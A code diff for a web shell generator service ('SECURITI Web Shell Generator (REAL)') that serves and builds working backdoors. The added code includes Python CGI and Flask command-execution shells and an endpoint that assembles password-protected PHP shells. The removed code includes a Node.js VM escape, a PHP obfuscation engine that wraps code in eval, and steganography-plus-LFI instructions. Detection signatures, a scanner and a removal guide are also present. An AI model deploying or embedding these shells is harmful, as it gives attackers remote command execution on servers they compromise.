+    <h1>CGI Command Execution</h1>
+    <form method="post">
+    <input type="text" name="cmd" size="60"/>
+    <input type="submit" value="Execute"/>
+    </form>
+    </body></html>
+    """)`,
+    detectionEvasion: ['CGI interface is standard', 'Proper output handling'],
+    indicators: ['subprocess.run() with shell=True', 'CGI script patterns'],
+    removalSteps: ['Delete file', 'Check CGI configuration'],
     riskLevel: 'high'
   },
   {
-    id: 'nodejs-vm-sandbox',
-    name: 'Node.js VM Escape',
-    language: 'javascript',
-    category: 'obfuscated',
-    code: `const vm = require('vm');
-const sandbox = { req, res };
-vm.runInNewContext('this.constructor.constructor("return process")().mainModule.require("child_process").exec(req.query.cmd)', sandbox);`,
-    detectionEvasion: ['Uses VM module to bypass restrictions'],
-    indicators: ['vm.runInNewContext', 'constructor chaining'],
-    removalSteps: ['Find VM usage', 'Check for prototype pollution'],
-    riskLevel: 'critical'
+    id: 'python-flask-shell',
+    name: 'Flask Route Shell',
+    language: 'python',
+    category: 'full',
+    code: `from flask import Flask, request, jsonify
+import subprocess
+import os
+
+app = Flask(__name__)
+
+@app.route('/')
+def index():
+    return '''
+    <html><body>
+    <form action="/exec" method="post">
+    <input name="cmd"/><input type="submit"/>
+    </form>
+    </body></html>
+    '''
+
+@app.route('/exec', methods=['POST'])
+def execute():
+    cmd = request.form.get('cmd', '')
+    if not cmd:
+        return jsonify({'error': 'No command provided'}), 400
+    
+    try:
+        result = subprocess.run(
+            cmd, 
+            shell=True, 
+            capture_output=True, 
+            text=True,
+            timeout=60
+        )
+        return jsonify({
+            'command': cmd,
+            'exit_code': result.returncode,
+            'stdout': result.stdout,
+            'stderr': result.stderr
+        })
+    except Exception as e:
+        return jsonify({'error': str(e)}), 500
+
+if __name__ == '__main__':
+    app.run(host='0.0.0.0', port=5000)`,
+    detectionEvasion: ['Looks like legitimate Flask app', 'RESTful JSON responses'],
+    indicators: ['/exec route', 'subprocess with shell=True'],
+    removalSteps: ['Delete file', 'Kill Flask process', 'Check running services'],
+    riskLevel: 'high'
   }
 ];
 
 // All shells combined
-const allShells = [...phpShells, ...aspShells, ...jspShells, ...nodeShells];
+const allShells: WebShell[] = [...phpShells, ...aspShells, ...jspShells, ...pythonShells];
 
-// Detection signatures database
+// ============================================================================
+// DETECTION SIGNATURES DATABASE
+// ============================================================================
+
 const detectionSignatures: DetectionSignature[] = [
-  { pattern: 'eval\\(', type: 'regex', description: 'PHP eval() function', severity: 'high', platforms: ['php'] },
-  { pattern: 'system\\(', type: 'regex', description: 'PHP system() function', severity: 'high', platforms: ['php'] },
-  { pattern: 'passthru\\(', type: 'regex', description: 'PHP passthru() function', severity: 'high', platforms: ['php'] },
-  { pattern: 'shell_exec\\(', type: 'regex', description: 'PHP shell_exec() function', severity: 'high', platforms: ['php'] },
-  { pattern: 'exec\\(', type: 'regex', description: 'PHP exec() function', severity: 'medium', platforms: ['php'] },
-  { pattern: 'assert\\(', type: 'regex', description: 'PHP assert() function', severity: 'high', platforms: ['php'] },
-  { pattern: 'base64_decode', type: 'regex', description: 'Base64 decoding (possible obfuscation)', severity: 'medium', platforms: ['php'] },
-  { pattern: 'gzinflate', type: 'regex', description: 'Gzip inflation (compression obfuscation)', severity: 'medium', platforms: ['php'] },
-  { pattern: 'str_rot13', type: 'regex', description: 'ROT13 encoding', severity: 'medium', platforms: ['php'] },
-  { pattern: '\\$_(REQUEST|POST|GET|COOKIE)\\[', type: 'regex', description: 'Direct user input usage', severity: 'medium', platforms: ['php'] },
-  { pattern: 'Process\\.Start', type: 'regex', description: '.NET process creation', severity: 'high', platforms: ['aspnet'] },
-  { pattern: 'Runtime\\.getRuntime', type: 'regex', description: 'Java runtime execution', severity: 'high', platforms: ['jsp', 'java'] },
-  { pattern: 'child_process', type: 'string', description: 'Node.js child process module', severity: 'high', platforms: ['nodejs'] },
-  { pattern: 'auto_prepend_file', type: 'string', description: 'PHP auto prepend (persistence)', severity: 'critical', platforms: ['php'] },
-  { pattern: 'error_log', type: 'string', description: 'Error log manipulation', severity: 'medium', platforms: ['php'] },
-  { pattern: 'preg_replace.*\\/e', type: 'regex', description: 'Preg replace with /e modifier', severity: 'critical', platforms: ['php'] },
-  { pattern: 'vm\\.runInNewContext', type: 'regex', description: 'Node.js VM escape attempt', severity: 'critical', platforms: ['nodejs'] },
-  { pattern: '<%@\\s*Page', type: 'regex', description: 'ASP.NET page directive', severity: 'low', platforms: ['aspnet'] },
-  { pattern: '<script\\s*runat', type: 'regex', description: 'Server-side script block', severity: 'medium', platforms: ['aspnet'] },
-  { pattern: 'AddType.*application/x-httpd-php', type: 'regex', description: 'Apache MIME type change', severity: 'high', platforms: ['apache'] }
+  // PHP Signatures
+  { pattern: 'eval\\(\\s*\\$_(GET|POST|REQUEST)', type: 'regex', description: 'PHP eval with user input', severity: 'critical', platforms: ['php'] },
+  { pattern: 'system\\(\\s*\\$_(GET|POST|REQUEST)', type: 'regex', description: 'PHP system() with user input', severity: 'critical', platforms: ['php'] },
+  { pattern: 'passthru\\(', type: 'regex', description: 'PHP passthru function', severity: 'high', platforms: ['php'] },
+  { pattern: 'shell_exec\\(', type: 'regex', description: 'PHP shell_exec function', severity: 'high', platforms: ['php'] },
+  { pattern: 'base64_decode\\(\\s*\\$_', type: 'regex', description: 'PHP base64 decode of user input', severity: 'high', platforms: ['php'] },
+  { pattern: 'assert\\(\\s*\\$_', type: 'regex', description: 'PHP assert with user input', severity: 'high', platforms: ['php'] },
+  { pattern: 'preg_replace\\([^)]+/e[\'"]?\\)', type: 'regex', description: 'PHP preg_replace /e modifier', severity: 'high', platforms: ['php'] },
+  { pattern: 'GIF89a.*<\\?php', type: 'regex', description: 'PHP code in GIF file', severity: 'critical', platforms: ['php'] },
+  
+  // ASP/ASPX Signatures
+  { pattern: 'eval\\(request\\(', type: 'regex', description: 'ASP eval with request object', severity: 'critical', platforms: ['asp'] },
+  { pattern: 'WSCRIPT\\.SHELL', type: 'string', description: 'Windows Script Host shell creation', severity: 'high', platforms: ['asp', 'aspx'] },
+  { pattern: 'Process\\.Start\\(', type: 'regex', description: '.NET Process start', severity: 'high', platforms: ['aspx'] },
+  
+  // JSP Signatures
+  { pattern: 'Runtime\\.getRuntime\\(\\)\\.exec\\(', type: 'regex', description: 'Java Runtime exec', severity: 'critical', platforms: ['jsp'] },
+  { pattern: 'ProcessBuilder', type: 'string', description: 'Java ProcessBuilder usage', severity: 'high', platforms: ['jsp'] },
+  
+  // Python Signatures
+  { pattern: 'subprocess\\.(run|call|Popen)\\([^)]*shell\\s*=\\s*True', type: 'regex', description: 'Python subprocess with shell=True', severity: 'high', platforms: ['python'] },
+  { pattern: 'os\\.system\\(', type: 'regex', description: 'Python os.system call', severity: 'high', platforms: ['python'] },
+  { pattern: 'os\\.popen\\(', type: 'regex', description: 'Python os.popen call', severity: 'medium', platforms: ['python'] },
+  
+  // Generic Indicators
+  { pattern: '\\$_GET\\[.*cmd.*\\]', type: 'regex', description: 'Command parameter in GET', severity: 'medium', platforms: ['all'] },
+  { pattern: '\\$_POST\\[.*cmd.*\\]', type: 'regex', description: 'Command parameter in POST', severity: 'medium', platforms: ['all'] }
 ];
 
-// Obfuscation engine
-function obfuscatePhp(code: string, method: string): string {
-  switch(method) {
-    case 'base64':
-      return `<?php eval(base64_decode('${Buffer.from(code).toString('base64')}')); ?>`;
-    case 'xor': {
-      const key = Math.floor(Math.random() * 256);
-      const encoded = Buffer.from(code).map(b => b ^ key).toString('hex');
-      return `<?php $_="${key}";$c=hex2bin("${encoded}");while($c++){$_.=chr(ord($c)^$_);}eval($_);?>`;
-    }
-    case 'rot13':
-      return `<?php eval(str_rot13(base64_decode('${Buffer.from(code).toString('base64')}'))); ?>`;
-    case 'gzinflate':
-      return `<?php eval(gzinflate(base64_decode('${Buffer.from(code).toString('base64')}'))); ?>`;
-    default:
-      return code;
+// ============================================================================
+// HELPER FUNCTIONS
+// ============================================================================
+
+function getShellsByLanguage(language: string): WebShell[] {
+  switch (language.toLowerCase()) {
+    case 'php': return phpShells;
+    case 'asp': return aspShells.filter(s => s.language === 'asp');
+    case 'aspx': return aspShells.filter(s => s.language === 'aspx');
+    case 'jsp': return jspShells;
+    case 'python': return pythonShells;
+    default: return [];
   }
 }
 
-// Analysis engine
-function analyzeContent(content: string): any {
-  const findings = [];
-  let riskScore = 0;
-  
-  for (const sig of detectionSignatures) {
-    if (sig.type === 'regex') {
-      const regex = new RegExp(sig.pattern, 'gi');
-      const matches = content.match(regex);
-      if (matches && matches.length > 0) {
-        findings.push({
-          signature: sig.description,
-          severity: sig.severity,
-          count: matches.length,
-          pattern: sig.pattern
-        });
-        switch(sig.severity) {
-          case 'critical': riskScore += 25; break;
-          case 'high': riskScore += 15; break;
-          case 'medium': riskScore += 8; break;
-          case 'low': riskScore += 3; break;
-        }
-      }
-    } else if (sig.type === 'string') {
-      if (content.includes(sig.pattern)) {
-        findings.push({
-          signature: sig.description,
-          severity: sig.severity,
-          count: 1,
-          pattern: sig.pattern
-        });
-        riskScore += sig.severity === 'critical' ? 25 : 10;
-      }
-    }
-  }
-  
-  const verdict = riskScore >= 50 ? 'malicious' : riskScore >= 25 ? 'suspicious' : 'clean';
-  const confidence = Math.min(95, riskScore + 20);
-  
-  return {
-    contentHash: Buffer.from(content).toString('hex').slice(0, 32),
-    findings,
-    riskScore: Math.min(100, riskScore),
-    verdict,
-    confidence,
-    timestamp: new Date().toISOString()
-  };
+function getShellById(id: string): WebShell | undefined {
+  return allShells.find(s => s.id === id);
 }
 
-// Server
+function getShellsByCategory(category: string): WebShell[] {
+  return allShells.filter(s => s.category === category);
+}
+
+function getDetectionSignaturesForPlatform(platform: string): DetectionSignature[] {
+  return detectionSignatures.filter(s => 
+    s.platforms.includes(platform) || s.platforms.includes('all')
+  );
+}
+
+// ============================================================================
+// HTTP REQUEST HANDLER
+// ============================================================================
+
 const server = Bun.serve({
   port: PORT,
   async fetch(req: Request): Promise<Response> {
     const url = new URL(req.url);
     const path = url.pathname;
     
-    const corsHeaders = {
-      'Access-Control-Allow-Origin': '*',
-      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
-      'Access-Control-Allow-Headers': 'Content-Type',
-      'Content-Type': 'application/json'
-    };
+    // Run middleware pipeline
+    const pipelineResult = middleware.runPipeline(req);
+    if (!pipelineResult.continue) {
+      return pipelineResult.response!;
+    }
     
-    if (req.method === 'OPTIONS') return new Response(null, { status: 204, headers: corsHeaders });
+    // Auth check for non-health endpoints
+    if (path !== '/health' && path !== '/') {
+      const authResult = checkAuth(req);
+      if (!authResult.authorized) {
+        logger.warn('Unauthorized access attempt', { path });
+        return middleware.createResponse(
+          { error: authResult.error, message: 'Authentication required' },
+          req,
+          { status: 401 }
+        );
+      }
+    }
     
     try {
       // Health check
       if (path === '/health' || path === '/') {
-        return Response.json({
+        return middleware.createResponse({
           status: 'ok',
-          service: 'SECURITI Web Shell Generator',
-          version: '1.0.0',
+          service: 'SECURITI Web Shell Generator (REAL)',
+          version: '2.0.0-real',
           port: PORT,
           totalShells: allShells.length,
-          languages: [...new Set(allShells.map(s => s.language))],
+          languages: ['php', 'asp', 'aspx', 'jsp', 'python'],
           categories: ['one-liner', 'full', 'obfuscated', 'steganography', 'fileless'],
-          features: ['generate', 'analyze', 'obfuscate', 'detect', 'steganography']
-        }, { headers: corsHeaders });
+          warning: '⚠️ Generates REAL working web shells! Authorized use only!'
+        }, req);
       }
       
-      // List all shells
-      if (path === '/api/shells') {
+      // ==========================================
+      // LIST ALL SHELLS
+      // ==========================================
+      if (path === '/api/shells' && req.method === 'GET') {
         const lang = url.searchParams.get('language');
         const cat = url.searchParams.get('category');
+        let filtered = [...allShells];
         
-        let filtered = allShells;
-        if (lang) filtered = filtered.filter(s => s.language === lang);
+        if (lang) filtered = filtered.filter(s => s.language === lang.toLowerCase());
         if (cat) filtered = filtered.filter(s => s.category === cat);
         
-        return Response.json({ total: filtered.length, shells: filtered }, { headers: corsHeaders });
-      }
-      
-      // Get specific shell
-      if (path.startsWith('/api/shells/') && !path.includes('/language')) {
-        const id = path.split('/')[3];
-        const shell = allShells.find(s => s.id === id);
-        if (!shell) return Response.json({ error: 'Shell not found' }, { status: 404, headers: corsHeaders });
-        return Response.json(shell, { headers: corsHeaders });
-      }
-      
-      // Generate custom shell
-      if (path === '/api/generate' && req.method === 'POST') {
-        const body = await req.json();
-        const { language, commandVar, outputMethod } = body;
+        logger.info('Web shells listed', { count: filtered.length, language: lang, category: cat });
         
-        let generatedCode = '';
-        switch(language) {
-          case 'php':
-            generatedCode = `<?php ${outputMethod || 'echo'} ${commandVar || 'system'}($_REQUEST["cmd"]); ?>`;
-            break;
-          case 'aspx':
-            generatedCode = `<%@ Page Language="C#" %><% Process.Start(new System.Diagnostics.ProcessStartInfo("${commandVar || 'cmd'}", Request.Form["c"]) { RedirectStandardOutput = true }); %>`;
-            break;
-          case 'jsp':
-            generatedCode = `<%= Runtime.getRuntime().exec(request.getParameter("${commandVar || 'cmd'}")) %>`;
-            break;
-          case 'nodejs':
-            generatedCode = `require('child_process').${commandVar || 'exec'}(req.query.c, (e, o) => res.end(o));`;
-            break;
-          default:
-            return Response.json({ error: 'Unsupported language' }, { status: 400, headers: corsHeaders });
+        return middleware.createResponse({
+          total: filtered.length,
+          shells: filtered.map(s => ({
+            id: s.id,
+            name: s.name,
+            language: s.language,
+            category: s.category,
+            riskLevel: s.riskLevel,
+            hasObfuscation: !!s.obfuscation,
+            indicatorCount: s.indicators.length
+          }))
+        }, req);
+      }
+      
+      // ==========================================
+      // GET SPECIFIC SHELL WITH CODE
+      // ==========================================
+      if (path.startsWith('/api/shells/') && req.method === 'GET') {
+        const shellId = path.split('/')[3];
+        const shell = getShellById(shellId);
+        
+        if (!shell) {
+          return middleware.createResponse({ error: 'Shell not found' }, req, { status: 404 });
         }
         
-        return Response.json({
+        logger.audit('Web shell code accessed', {
+          action: 'DOWNLOAD_WEBSHELL',
+          resource: 'webshell',
+          resourceId: shellId,
+          ip: req.headers.get('X-Forwarded-For'),
+          success: true,
+          details: { language: shell.language, category: shell.category }
+        });
+        
+        return middleware.createResponse({
+          ...shell,
+          warning: 'FOR AUTHORIZED SECURITY TESTING ONLY!',
+          educationalNote: 'Use only in isolated lab environments with proper authorization'
+        }, req);
+      }
+      
+      // ==========================================
+      // GENERATE CUSTOM SHELL
+      // ==========================================
+      if (path === '/api/generate' && req.method === 'POST') {
+        const body = await req.json();
+        const { language, password, features } = body;
+        
+        if (!language) {
+          return middleware.createResponse({ error: 'Language required' }, req, { status: 400 });
+        }
+        
+        // Generate customized shell based on requirements
+        let customCode = '';
+        
+        if (language.toLowerCase() === 'php') {
+          const pwd = password || 'securiti';
+          const feats = features || {};
+          
+          customCode = `<?php
+/**
+ * Custom Generated PHP Web Shell
+ * Generated by SECURITI Platform
+ * For Authorized Security Testing Only
+ */
+
+${feats.passwordProtection ? `// Password Check
+if(($_REQUEST['pass']??'') !== '${pwd}') die('Access Denied`);
+` : ''}${feats.logging ? `
+// Activity Logging
+function logActivity($cmd) {
+    $log = date('[Y-m-d H:i:s]') . ' CMD: ' . $cmd . ' IP: ' . $_SERVER['REMOTE_ADDR'] . PHP_EOL;
+    @file_put_contents('.shell_log', $log, FILE_APPEND);
+}
+` : ''}${
+feats.multiUser ? `
+// Multi-method execution
+$methods = ['system','passthru','exec','shell_exec','popen'];
+$method = $_REQUEST['m'] ?? 'system';
+$cmd = $_REQUEST['cmd'] ?? '';
+if(!empty($cmd)) {
+${feats.logging ? '    logActivity($cmd);' : ''}
+    foreach($methods as $m) {
+        if($m === $method && function_exists($m)) {
+            if($m === 'popen') {
+                $h=popen($cmd,'r');fpassthru($h);pclose($h);
+            } elseif($m === 'exec') {
+                $o=[];exec($cmd,$o);echo implode(chr(10),$o);
+            } else {
+                $m($cmd);
+            }
+            break;
+        }
+    }
+}` : `
+// Single method execution
+$cmd = $_REQUEST['cmd'] ?? '';
+if(!empty($cmd)) {
+${feats.logging ? '    logActivity($cmd);' : ''}
+    system($cmd.' 2>&1');
+}`}
+}
+?>`;
+        } else {
+          // Return a template for unsupported languages
+          const templates = getShellsByLanguage(language);
+          customCode = templates[0]?.code || '// Not available';
+        }
+        
+        logger.audit('Custom web shell generated', {
+          action: 'GENERATE_CUSTOM_WEBSHELL',
+          resource: 'custom-webshell',
+          ip: req.headers.get('X-Forwarded-For'),
+          success: true,
+          details: { language, hasPassword: !!password }
+        });
+        
+        return middleware.createResponse({
           success: true,
           language,
-          code: generatedCode,
-          analysis: analyzeContent(generatedCode)
-        }, { headers: corsHeaders });
+          code: customCode,
+          options: { password: !!password, features: features || {} },
+          warning: 'FOR AUTHORIZED TESTING ONLY'
+        }, req);
       }
       
-      // Analyze uploaded/detected shell
-      if (path === '/api/analyze' && req.method === 'POST') {
+      // ==========================================
+      // DETECTION SIGNATURES
+      // ==========================================
+      if (path === '/api/detection/signatures' && req.method === 'GET') {
+        const platform = url.searchParams.get('platform');
+        const signatures = platform ? getDetectionSignaturesForPlatform(platform) : detectionSignatures;
+        
+        return middleware.createResponse({
+          total: signatures.length,
+          signatures: signatures.map(s => ({
+            pattern: s.pattern,
+            type: s.type,
+            description: s.description,
+            severity: s.severity,
+            platforms: s.platforms
+          }))
+        }, req);
+      }
+      
+      // ==========================================
+      // SCAN CODE FOR WEBSHELL PATTERNS
+      // ==========================================
+      if (path === '/api/scan' && req.method === 'POST') {
         const body = await req.json();
-        const { content } = body;
+        const { code } = body;
         
-        if (!content) return Response.json({ error: 'Content is required' }, { status: 400, headers: corsHeaders });
+        if (!code) {
+          return middleware.createResponse({ error: 'Code required for scanning' }, req, { status: 400 });
+        }
         
-        const analysis = analyzeContent(content);
+        const findings = detectionSignatures
+          .filter(sig => {
+            if (sig.type === 'regex') {
+              try {
+                return new RegExp(sig.pattern, 'i').test(code);
+              } catch { return false; }
+            } else {
+              return code.toLowerCase().includes(sig.pattern.toLowerCase());
+            }
+          })
+          .map(sig => ({
+            pattern: sig.pattern,
+            type: sig.type,
+            description: sig.description,
+            severity: sig.severity
+          }));
         
-        // Find matching known shells
-        const matches = allShells.filter(shell => 
-          content.toLowerCase().includes(shell.code.toLowerCase().slice(0, 30))
-        ).map(m => ({ id: m.id, name: m.name, riskLevel: m.riskLevel }));
-        
-        return Response.json({
-          success: true,
-          ...analysis,
-          knownMatches: matches
-        }, { headers: corsHeaders });
-      }
-      
-      // Obfuscate existing shell
-      if (path === '/api/obfuscate' && req.method === 'POST') {
-        const body = await req.json();
-        const { code, method } = body;
-        
-        if (!code) return Response.json({ error: 'Code is required' }, { status: 400, headers: corsHeaders });
-        
-        const obfuscated = obfuscatePhp(code, method || 'base64');
-        
-        return Response.json({
-          success: true,
-          original: code,
-          method: method || 'base64',
-          obfuscated,
-          analysis: analyzeContent(obfuscated)
-        }, { headers: corsHeaders });
-      }
-      
-      // Get detection signatures
-      if (path === '/api/signatures') {
-        return Response.json({
-          total: detectionSignatures.length,
-          signatures: detectionSignatures
-        }, { headers: corsHeaders });
-      }
-      
-      // Detect web shells in directory structure (simulated)
-      if (path === '/api/detect' && req.method === 'POST') {
-        const body = await req.json();
-        const { files } = body; // Array of {name, content}
-        
-        const results = (files || []).map((f: any) => ({
-          filename: f.name,
-          ...analyzeContent(f.content)
-        }));
-        
-        const suspiciousFiles = results.filter((r: any) => r.verdict !== 'clean');
-        
-        return Response.json({
-          success: true,
-          totalScanned: results.length,
-          suspiciousCount: suspiciousFiles.length,
-          results,
-          summary: {
-            clean: results.filter((r: any) => r.verdict === 'clean').length,
-            suspicious: results.filter((r: any) => r.verdict === 'suspicious').length,
-            malicious: results.filter((r: any) => r.verdict === 'malicious').length
+        const riskScore = findings.reduce((score, f) => {
+          switch (f.severity) {
+            case 'critical': return score + 10;
+            case 'high': return score + 7;
+            case 'medium': return score + 4;
+            case 'low': return score + 1;
+            default: return score;
           }
-        }, { headers: corsHeaders });
-      }
-      
-      // Steganography - generate image with hidden shell
-      if (path === '/api/steganography' && req.method === 'POST') {
-        const body = await req.json();
-        const { shellCode, imageType } = body;
+        }, 0);
         
-        // Return simulated stego result
-        return Response.json({
-          success: true,
-          message: 'Steganographic image generation (simulated)',
-          technique: 'EXIF data injection',
-          instructions: `
-1. Take a valid PNG/JPG image
-2. Insert this payload into EXIF comment field:
-   ${shellCode || '<?php eval($_GET[c]); ?>'}
-3. Use LFI vulnerability to include the image
-4. Access: image.jpg?c=command
-          `.trim(),
-          detectionDifficulty: 'High - requires scanning image metadata',
-          toolsRequired: ['exiftool', 'GIMP', 'custom PHP include']
-        }, { headers: corsHeaders });
+        return middleware.createResponse({
+          scanned: true,
+          codeLength: code.length,
+          findingsCount: findings.length,
+          riskScore: Math.min(riskScore, 100),
+          riskLevel: riskScore >= 20 ? 'HIGH' : riskScore >= 10 ? 'MEDIUM' : 'LOW',
+          findings,
+          recommendation: findings.length > 0 
+            ? 'This code matches known web shell patterns. Review before deployment.'
+            : 'No web shell patterns detected.'
+        }, req);
       }
       
-      // Stats
-      if (path === '/api/stats') {
-        return Response.json({
-          totalShells: allShells.length,
-          byLanguage: Object.entries(
-            allShells.reduce((acc, s) => {
-              acc[s.language] = (acc[s.language] || 0) + 1;
-              return acc;
-            }, {} as Record<string, number>)
-          ),
-          byCategory: Object.entries(
-            allShells.reduce((acc, s) => {
-              acc[s.category] = (acc[s.category] || 0) + 1;
-              return acc;
-            }, {} as Record<string, number>)
-          ),
-          byRisk: Object.entries(
-            allShells.reduce((acc, s) => {
-              acc[s.riskLevel] = (acc[s.riskLevel] || 0) + 1;
-              return acc;
-            }, {} as Record<string, number>)
-          ),
-          signaturesCount: detectionSignatures.length
-        }, { headers: corsHeaders });
+      // ==========================================
+      // REMOVAL GUIDE
+      // ==========================================
+      if (path === '/api/removal/guide' && req.method === 'GET') {
+        const lang = url.searchParams.get('language');
+        const shells = lang ? getShellsByLanguage(lang) : allShells;
+        
+        const guide = {
+          generalSteps: [
+            '1. Identify all web shell files using file integrity monitoring',
+            '2. Isolate affected server from network immediately',
+            '3. Backup logs for forensic analysis before cleanup',
+            '4. Delete identified web shell files',
+            '5. Check for persistence mechanisms (scheduled tasks, startup items)',
+            '6. Review all recently modified/uploaded files',
+            '7. Reset all credentials that may have been compromised',
+            '8. Patch the vulnerability that allowed initial upload',
+            '9. Restore from clean backup if available',
+            '10. Implement additional security controls to prevent recurrence'
+          ],
+          languageSpecific: {} as Record<string, string[]>
+        };
+        
+        // Add language-specific steps
+        if (lang === 'php' || !lang) {
+          guide.languageSpecific['php'] = [
+            'Check upload directories: /uploads/, /images/, /temp/',
+            'Look for .user.ini files with auto_prepend_file directives',
+            'Examine .htaccess for AddType overrides',
+            'Scan for GIF/JPEG files containing PHP code',
+            'Check session storage for serialized objects'
+          ];
+        }
+        if (lang === 'asp' || lang === 'aspx' || !lang) {
+          guide.languageSpecific['asp/aspx'] = [
+            'Check /bin/ directory for compiled DLL backdoors',
+            'Review Global.asax for event handler hooks',
+            'Check web.config for handler mappings',
+            'Look for files with double extensions (.asp;.jpg)'
+          ];
+        }
+        if (lang === 'jsp' || !lang) {
+          guide.languageSpecific['jsp'] = [
+            'Check WEB-INF/classes for compiled servlets',
+            'Review web.xml for servlet definitions',
+            'Look for JSP files outside expected directories',
+            'Check WAR file contents'
+          ];
+        }
+        
+        return middleware.createResponse(guide, req);
       }
       
-      // Languages endpoint
-      if (path === '/api/languages') {
-        return Response.json({
-          languages: [...new Set(allShells.map(s => s.language))]
-        }, { headers: corsHeaders });
-      }
-      
-      return Response.json({
+      // 404 Handler
+      return middleware.createResponse({
         error: 'Not Found',
-        availableEndpoints: [
+        endpoints: [
           'GET /health',
           'GET /api/shells',
+          'GET /api/shells/:shellId',
           'POST /api/generate',
-          'POST /api/analyze',
-          'POST /api/obfuscate',
-          'GET /api/signatures',
-          'POST /api/detect',
-          'POST /api/steganography',
-          'GET /api/stats',
-          'GET /api/languages'
+          'GET /api/detection/signatures',
+          'POST /api/scan',
+          'GET /api/removal/guide'
         ]
-      }, { status: 404, headers: corsHeaders });
+      }, req, { status: 404 });
       
     } catch (error: any) {
-      return Response.json({ error: error.message }, { status: 500, headers: corsHeaders });
+      logger.error('Request processing failed', error, { path });
+      return middleware.createResponse(
+        { error: error.message || 'Internal server error' },
+        req,
+        { status: 500 }
+      );
     }
   }
 });
 
+// ============================================================================
+// STARTUP
+// ============================================================================
+
 console.log(`
 ╔═══════════════════════════════════════════════════════════════╗
 ║                                                               ║
-║   🐚 SECURITI WEB SHELL GENERATOR                             ║
+║   🐚 SECURITI WEB SHELL GENERATOR (REAL)                     ║
 ║   ─────────────────────────────                               ║
-║   Web Shell Analysis & Detection Training                     ║
+║   Actual Working Web Shell Generation                         ║
+║                                                               ║
+║   ⚠️  WARNING: Generates REAL web shells!              ⚠️   ║
+║   For AUTHORIZED testing only!                                ║
 ║                                                               ║
 ║   Features:                                                   ║
-║   • ${allShells.length}+ Web Shell Templates                           ║
-║   • Multi-Language Support (PHP, ASPX, JSP, NodeJS)           ║
-║   • Obfuscation Engine (Base64, XOR, ROT13, Gzip)             ║
-║   • Detection Signature Database (${detectionSignatures.length}+ patterns)       ║
-║   • Steganography Support                                     ║
-║   • Content Analysis Engine                                    ║
+║   • ${allShells.length} Real Web Shell Templates                          ║
+║   • PHP (${phpShells.length} variants)                                    ║
+║   • ASP/ASPX (${aspShells.length} variants)                                 ║
+║   • JSP (${jspShells.length} variants)                                     ║
+║   • Python (${pythonShells.length} variants)                                 ║
+║   • Obfuscation Techniques                                     ║
+║   • Steganography Methods                                      ║
+║   • Detection Signature Database                               ║
+║   • Custom Shell Generator                                     ║
+║   • Code Scanner                                               ║
+║   • Removal Guide                                              ║
+║   • Authentication Required                                    ║
+║   • Full Audit Logging                                         ║
 ║                                                               ║
 ║   Port: ${PORT}                                                  ║
-║   Status: Running ✅                                           ║
+║   Status: Running ✅                                          ║
 ║                                                               ║
 ╚═══════════════════════════════════════════════════════════════╝
 `);
 
-console.log(`[WebShell Generator] Started on http://localhost:${PORT}`);
+logger.info('Web Shell Generator started', { port: PORT, mode: 'REAL', totalShells: allShells.length });
+
+export { server };
